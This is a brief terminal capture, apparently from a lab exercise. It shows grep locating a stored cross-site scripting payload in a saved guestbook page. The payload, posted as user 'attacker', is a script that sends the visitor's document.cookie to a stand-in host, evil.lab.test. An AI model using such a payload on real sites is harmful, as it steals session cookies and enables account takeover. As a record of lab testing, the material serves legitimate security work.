@@ -1,0 +1,5 @@
+└─$ grep -n -F '<script>fetch' /tmp/xss-page.html
+
+27:<div class="card"><ul><li><strong>attacker</strong> <small>2026-11-24 03:59:34</small><br><script>fetch("http://evil.lab.test:8000/collect?c="+encodeURIComponent(document.cookie))</script></li><li><strong>alice</strong> <small>2026-11-24 03:59:14</small><br>欢迎来到留言板。</li></ul></div>
+
+[0]
